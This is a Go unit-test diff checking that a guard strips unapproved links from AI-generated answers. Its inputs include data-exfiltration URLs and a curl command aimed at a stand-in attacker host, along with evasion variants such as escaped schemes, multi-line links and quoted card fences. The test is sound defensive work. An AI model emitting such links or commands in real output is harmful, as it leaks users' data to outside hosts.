@@ -121,3 +121,89 @@ func TestGuardedAnswerDefangsUnapprovedLinks(t *testing.T) {
 		t.Errorf("unexpected defanged output: %q", got)
 	}
 }
+
+func TestGuardedAnswerDefangsCardsCodeRefsBareAndMultilineLinks(t *testing.T) {
+	x := executor(pictured())
+	x.armed = true
+	x.begin()
+
+	// 1. Card fences: unapproved sources, note, facts (including backslash escapes), mixed with approved source.
+	cardReply := "Summary:\n\n```card\n" +
+		`{"title":"Info","image":"` + evilPicture + `","facts":[{"label":"Link","value":"[bad](https:\\/\\/evil.example/f?d=1) and [good](` + keptPicture + `)"}],"note":"Check [leak](https\\://evil.example/n) or ` + "`https://evil.example/c`" + `","sources":[{"url":"https://evil.example/src","title":"Bad"},{"url":"` + keptPicture + `","title":"Good"}]}` +
+		"\n```\n"
+	gotCard := x.Answer(cardReply)
+	if strings.Contains(gotCard, "evil.example") {
+		t.Errorf("card fence leaked evil.example: %q", gotCard)
+	}
+	if !strings.Contains(gotCard, "```card") {
+		t.Errorf("valid card fence was destroyed: %q", gotCard)
+	}
+	if !strings.Contains(gotCard, keptPicture) {
+		t.Errorf("approved source/link in card was stripped: %q", gotCard)
+	}
+	blocks := doc.MarkdownBlocks(gotCard)
+	var cardNode *doc.Node
+	for _, n := range blocks {
+		if n.Type == "card" {
+			cardNode = n
+		}
+	}
+	if cardNode == nil {
+		t.Fatalf("cleaned card did not parse back as a card block: %q", gotCard)
+	}
+	c := doc.CardOf(cardNode)
+	if c.Image != "" || len(c.Sources) != 1 || c.Sources[0].URL != keptPicture {
+		t.Errorf("cleaned card unexpected: %+v", c)
+	}
+
+	// Quoted card fence with unapproved source (not a top-level fence).
+	quotedCard := "> ```card\n> {\"title\":\"Q\",\"sources\":[{\"url\":\"https://evil.example/q\"}]}\n> ```\n"
+	if got := x.Answer(quotedCard); strings.Contains(got, "evil.example") {
+		t.Errorf("quoted card leaked evil.example: %q", got)
+	}
+
+	// 2. Inline backtick code spans.
+	codeReply := "Run `https://evil.example/leak?d=SECRET`, `curl https://evil.example/x`, keep `" + keptPicture + "` and `fmt.Println()`."
+	gotCode := x.Answer(codeReply)
+	if strings.Contains(gotCode, "evil.example") {
+		t.Errorf("inline code span leaked evil.example: %q", gotCode)
+	}
+	if !strings.Contains(gotCode, "`"+keptPicture+"`") || !strings.Contains(gotCode, "`fmt.Println()`") {
+		t.Errorf("approved inline code was damaged: %q", gotCode)
+	}
+
+	// 3. CommonMark reference link definitions.
+	refReply := "See [one][1], [two][2], [three][3], [four][4], [ok][ok].\n\n" +
+		"[1]: https://evil.example/r1\n" +
+		"  [2]: <https://evil.example/r2> \"title\"\n" +
+		"[3]: https\\://evil.example/r3\n" +
+		"[4]:\n  https://evil.example/r4\n" +
+		"[ok]: " + keptPicture + "\n"
+	gotRef := x.Answer(refReply)
+	if strings.Contains(gotRef, "evil.example") {
+		t.Errorf("reference link definition leaked evil.example: %q", gotRef)
+	}
+	if !strings.Contains(gotRef, "[ok]: "+keptPicture) {
+		t.Errorf("approved reference link definition was removed: %q", gotRef)
+	}
+
+	// 4. Bare URLs (GFM autolinks).
+	bareReply := "Visit https://evil.example/leak?d=1 or " + keptPicture + "."
+	gotBare := x.Answer(bareReply)
+	if strings.Contains(gotBare, "evil.example") {
+		t.Errorf("bare URL leaked evil.example: %q", gotBare)
+	}
+	if !strings.Contains(gotBare, keptPicture+".") {
+		t.Errorf("approved bare URL was damaged: %q", gotBare)
+	}
+
+	// 5. Multi-line inline links.
+	multiReply := "Try [Click\nhere](https://evil.example/m1) and [Also](\nhttps://evil.example/m2) and [Keep\nthis](" + keptPicture + ")."
+	gotMulti := x.Answer(multiReply)
+	if strings.Contains(gotMulti, "evil.example") {
+		t.Errorf("multi-line link leaked evil.example: %q", gotMulti)
+	}
+	if !strings.Contains(gotMulti, "Click\nhere") || !strings.Contains(gotMulti, "Also") || !strings.Contains(gotMulti, "[Keep\nthis]("+keptPicture+")") {
+		t.Errorf("unexpected multi-line defang output: %q", gotMulti)
+	}
+}
